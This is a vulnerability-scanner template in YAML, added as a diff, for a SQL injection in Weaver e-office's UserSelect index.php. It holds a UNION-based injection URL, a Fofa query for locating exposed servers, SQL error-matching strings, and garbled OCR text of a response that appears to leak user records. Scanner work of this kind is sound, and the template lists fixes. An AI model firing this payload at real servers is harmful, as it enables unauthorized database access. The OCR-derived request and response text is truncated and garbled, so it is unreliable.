@@ -1,0 +1,134 @@
+Id:
+VulnIde: 'vuln-Tss-20674'
+Name: '泛微e-office index.php sql注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/E-mobile/App/System/UserSelect/indeX.php?m=getUserLists&privId=1+UNION+ALL+SELECT+NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(md5'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      GET-/E-mobile/App/System/UserSelect/indeX.php?m=getUserLists&privId=1+UNION+ALL+SELECT+NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(md5
+    Remark: 'OCR 语料请求（图片识别，可能有误差）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 40
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】泛微e-office index.php sql注入漏洞
+  【文章摘要】Fofa语法((header=&quot;general/login/index.php&quot; || body=&quot;/general/login/view//images/updateLoad.gif&quot;    || (body=&quot;szFeatures&quot; &amp;amp;&amp;amp; body=&quot;eoffice&quot;) || header...
+  【文章关键词】泛微e-office index.php sql注入漏洞
+  
+  【复现要点（OCR 语料节选，联合文章上下文判读）】
+  --- img 1743652436367037.png ---
+  GET-/E-mobile/App/System/UserSelect/indeX.php?m=getUserLists&privId=1+UNION+ALL+SELECT+NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(md5
+  ↑
+  （123))---HTTP/1.1
+  ac59075b964b07152d234b70Aaab*
+  1 of 1
+  Content-Tvpe:·application/json
+  URL:
+  HTTP/1.1·200-0K
+  Host
+  Date:-Thu,·27-Feb-2025-03:10:53-GMT
+  Server:-Apache/2.0.47-(Win32)-PHP/5.2.5
+  X-Powered-By:-PHP/5.2.5
+  S
+  Set-Cookie:-L0GIN_LANG=cn;·eXpires=Wed,-24-Nov-2027-03:10:53-GMT
+  Content-Type:-text/html;-charset=utf-8
+  Content-Length:-609
+  <br-/>
+  <b>Warning</b>:-·mysql_fetch_assoc():·supplied-argument-is·not-a-valid-MySQL·result·resource-in
+  <b>D:\eoffice\webroot\E-mobile\App\System\UserSelect\index.php</b>-on-1ine-<b>49</b><br-/>
+  "USER_NAME":"\u7cfb\u7edf\u7ba1\u7406\u5458
+  "，"DEPTID"："7"
+  "DEPT_NAME":"\u4eba\u529b\u8d44\u6e90\u4e2d\u5fc3
+  人力货
+  ","USER_PRIV":"1","PRIV_NAME":"OA\u7ba1\u7406\u545
+  
+  【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+  【语料来源】xsssql 图片 OCR（xsssql/aid-42303）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=142303
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微e-office index.php sql注入漏洞
+    Description: |
+      【语料描述】泛微e-office index.php sql注入漏洞
+      【文章摘要】Fofa语法((header=&quot;general/login/index.php&quot; || body=&quot;/general/login/view//images/updateLoad.gif&quot;    || (body=&quot;szFeatures&quot; &amp;amp;&amp;amp; body=&quot;eoffice&quot;) || header...
+      【文章关键词】泛微e-office index.php sql注入漏洞
+      
+      【复现要点（OCR 语料节选，联合文章上下文判读）】
+      --- img 1743652436367037.png ---
+      GET-/E-mobile/App/System/UserSelect/indeX.php?m=getUserLists&privId=1+UNION+ALL+SELECT+NULL,NULL,NULL,NULL,NULL,NULL,CONCAT(md5
+      ↑
+      （123))---HTTP/1.1
+      ac59075b964b07152d234b70Aaab*
+      1 of 1
+      Content-Tvpe:·application/json
+      URL:
+      HTTP/1.1·200-0K
+      Host
+      Date:-Thu,·27-Feb-2025-03:10:53-GMT
+      Server:-Apache/2.0.47-(Win32)-PHP/5.2.5
+      X-Powered-By:-PHP/5.2.5
+      S
+      Set-Cookie:-L0GIN_LANG=cn;·eXpires=Wed,-24-Nov-2027-03:10:53-GMT
+      Content-Type:-text/html;-charset=utf-8
+      Content-Length:-609
+      <br-/>
+      <b>Warning</b>:-·mysql_fetch_assoc():·supplied-argument-is·not-a-valid-MySQL·result·resource-in
+      <b>D:\eoffice\webroot\E-mobile\App\System\UserSelect\index.php</b>-on-1ine-<b>49</b><br-/>
+      "USER_NAME":"\u7cfb\u7edf\u7ba1\u7406\u5458
+      "，"DEPTID"："7"
+      "DEPT_NAME":"\u4eba\u529b\u8d44\u6e90\u4e2d\u5fc3
+      人力货
+      ","USER_PRIV":"1","PRIV_NAME":"OA\u7ba1\u7406\u545
+      
+      【判定依据】响应出现语料截图中的特征（OCR 识别，可能有误差）即判定。
+      【语料来源】xsssql 图片 OCR（xsssql/aid-42303）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-42303, OCR)
+    Description: |
+      [Corpus-OCR] SQL Injection (xsssql aid-42303). Probe request and match features are recovered via OCR from corpus screenshots; OCR errors are possible, treat results as low-confidence.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
